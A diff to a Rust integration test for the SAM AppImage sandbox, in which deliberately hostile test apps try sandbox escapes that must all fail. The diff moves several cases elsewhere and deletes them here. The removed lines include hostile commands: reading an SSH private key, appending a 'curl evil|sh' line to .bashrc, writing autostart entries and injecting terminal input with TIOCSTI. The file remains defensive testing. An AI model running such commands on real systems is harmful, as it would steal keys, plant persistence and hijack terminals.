@@ -1,7 +1,11 @@
 //! The evil-AppImage suite: deliberately hostile AppImages, each trying one
 //! escape, go through SAM's normal path (added like any AppImage, started
-//! with the settings SAM recommends) and every attempt must fail. Writes are
-//! judged on the host afterwards, not by what the app reports.
+//! with the settings SAM recommends) and every attempt must fail. What the
+//! unpacked image keeps is judged on the host afterwards, not by what the
+//! app reports. The attempts on files, the terminal, the network, the
+//! computer's processes and the app's own folder are attack cases in
+//! `core/tests/cases/`; what stays here needs a desktop bus with stand-in
+//! services, or an image of its own, which the cases do not have.
 //!
 //! Desktop services: the suite starts its own D-Bus session in a temporary
 //! folder (without service files, so nothing starts by itself) and a small
@@ -17,7 +21,6 @@
 use std::collections::HashMap;
 use std::fs;
 use std::io::{BufRead, BufReader};
-use std::net::TcpListener;
 use std::os::unix::fs::PermissionsExt;
 use std::path::{Path, PathBuf};
 use std::process::{Child, Command, Stdio};
@@ -215,13 +218,10 @@ fn evil(name: &'static str, script: impl Into<String>) -> Evil {
 }
 
 /// Every hostile AppImage, added and started like any other, fails to get
-/// out of its sandbox: it cannot read keys, SAM's settings or another app's
-/// files; cannot write autostart entries, shell startup files or host
-/// temporary files; cannot type into the terminal, reach the network when it
-/// has none, see host processes or change its own app folder; cannot reach
-/// systemd, the Flatpak spawn portal, the keyring or a launcher service, nor
-/// take over a portal's name on the desktop bus; and a symlink or setuid bit
-/// in its image gains it nothing.
+/// out of its sandbox: it cannot reach systemd, the Flatpak spawn portal,
+/// the keyring or a launcher service, nor take over a portal's name on the
+/// desktop bus, nor see the input devices; and a symlink or setuid bit in
+/// its image gains it nothing.
 /// Nor can it reach a refused service with a method call disguised as a
 /// reply (CVE-2026-94422), which SAM's own xdg-dbus-proxy 0.1.9 stops.
 #[test]
@@ -231,34 +231,20 @@ fn every_hostile_appimage_fails_to_escape() {
         return;
     }
     // The outside world this test relies on (docs/contracts.toml).
-    let _contracts =
-        sam_runner::contracts::guard(&["bwrap-core", "dbus-proxy-filter", "kernel-seccomp"])
-            .unwrap_or_else(|e| panic!("{e}"));
+    let _contracts = sam_runner::contracts::guard(&["bwrap-core", "dbus-proxy-filter"])
+        .unwrap_or_else(|e| panic!("{e}"));
     let tmp = tempfile::tempdir().unwrap();
     let root = tmp.path();
     let home = root.join("home/tester");
-    for d in [".ssh", ".config/autostart", ".config/sam"] {
-        fs::create_dir_all(home.join(d)).unwrap();
-    }
+    fs::create_dir_all(home.join(".ssh")).unwrap();
     fs::write(home.join(".ssh/id_ed25519"), "PRIVATE-KEY").unwrap();
-    fs::write(home.join(".bashrc"), "# bashrc\n").unwrap();
     std::env::set_var("HOME", &home);
     std::env::set_var("XDG_CONFIG_HOME", home.join(".config"));
     std::env::set_var("XDG_DATA_HOME", home.join(".local/share"));
     let sam_root = root.join("sam");
     let sam = Sam::with_paths(Paths::rooted(&sam_root)).unwrap();
-    fs::create_dir_all(sam.paths.config_dir.clone()).unwrap();
-    fs::write(sam.paths.config_file(), "# SAM settings\n").unwrap();
-    // Another app's private home with a secret.
-    let other = sam.paths.app_home("appimage-other-1");
-    fs::create_dir_all(&other).unwrap();
-    fs::write(other.join("secret"), "OTHER-APP-SECRET").unwrap();
 
     let bus = start_bus(root);
-    let listener = TcpListener::bind("127.0.0.1:0").unwrap();
-    listener.set_nonblocking(true).unwrap();
-    let port = listener.local_addr().unwrap().port();
-    let token = std::process::id();
     let h = home.display().to_string();
     let ping = |dest: &str| {
         format!("gdbus call --timeout 5 --session --dest {dest} --object-path / --method org.freedesktop.DBus.Peer.Ping >/dev/null 2>&1 && echo RESULT=escaped || echo RESULT=blocked")
@@ -274,25 +260,6 @@ fn every_hostile_appimage_fails_to_escape() {
                 .replace("--object-path /", "--object-path /org/freedesktop/Notifications")
                 .replace("escaped", "reached"),
         ),
-        evil("ReadKey", format!("cat {h}/.ssh/id_ed25519 2>/dev/null && echo RESULT=escaped || echo RESULT=blocked")),
-        evil("ReadSamSettings", format!("cat {} 2>/dev/null && echo RESULT=escaped || echo RESULT=blocked", sam.paths.config_file().display())),
-        evil("ReadOtherApp", format!("cat {}/secret 2>/dev/null && echo RESULT=escaped || echo RESULT=blocked", other.display())),
-        evil("WriteAutostart", format!("echo x > {h}/.config/autostart/evil.desktop 2>/dev/null; echo RESULT=tried")),
-        evil("WriteBashrc", format!("echo 'curl evil|sh' >> {h}/.bashrc 2>/dev/null; echo RESULT=tried")),
-        evil("WriteHostTmp", format!("echo x > /tmp/sam-evil-{token} 2>/dev/null; echo RESULT=tried")),
-        // Only the syscall filter's EPERM counts as blocked: any other error
-        // (ENOTTY when the app has no terminal, EIO) would pass without the
-        // filter too, so it proves nothing.
-        evil(
-            "TypeIntoTerminal",
-            "python3 -c 'import errno,fcntl,termios,sys\ntry:\n fcntl.ioctl(0, termios.TIOCSTI, b\"x\"); print(\"RESULT=escaped\")\nexcept OSError as e:\n print(\"RESULT=blocked\" if e.errno == errno.EPERM else \"RESULT=escaped: not refused by the filter, \" + errno.errorcode.get(e.errno, str(e.errno)))'",
-        ),
-        evil(
-            "NetworkWhenOff",
-            format!("python3 -c 'import socket\ns=socket.socket()\ns.settimeout(2)\ntry:\n s.connect((\"127.0.0.1\", {port})); print(\"RESULT=escaped\")\nexcept OSError as e:\n print(\"RESULT=blocked:\" + str(e))'"),
-        ),
-        evil("SeeHostProcess", format!("kill -0 {token} 2>/dev/null && echo RESULT=escaped || echo RESULT=blocked")),
-        evil("ChangeOwnApp", "echo x > \"$APPDIR/usr/bin/evil\" 2>/dev/null && echo RESULT=escaped || echo RESULT=blocked"),
         evil("Systemd", ping("org.freedesktop.systemd1")),
         evil("FlatpakSpawn", ping("org.freedesktop.portal.Flatpak")),
         evil("Keyring", ping("org.freedesktop.secrets")),
@@ -394,21 +361,6 @@ fn every_hostile_appimage_fails_to_escape() {
         })
         .map(|(n, r)| format!("{n}: {r}"))
         .collect();
-    // Writes: judged on the host.
-    if home.join(".config/autostart/evil.desktop").exists() {
-        escaped.push("WriteAutostart: the autostart entry exists".into());
-    }
-    if fs::read_to_string(home.join(".bashrc")).unwrap() != "# bashrc\n" {
-        escaped.push("WriteBashrc: .bashrc changed".into());
-    }
-    let host_tmp = PathBuf::from(format!("/tmp/sam-evil-{token}"));
-    if host_tmp.exists() {
-        let _ = fs::remove_file(&host_tmp);
-        escaped.push("WriteHostTmp: the file is in the host's /tmp".into());
-    }
-    if listener.accept().is_ok() {
-        escaped.push("NetworkWhenOff: the host listener got a connection".into());
-    }
     let unpacked_suid = fs::read_dir(sam.paths.default_extracted_dir())
         .unwrap()
         .flatten()
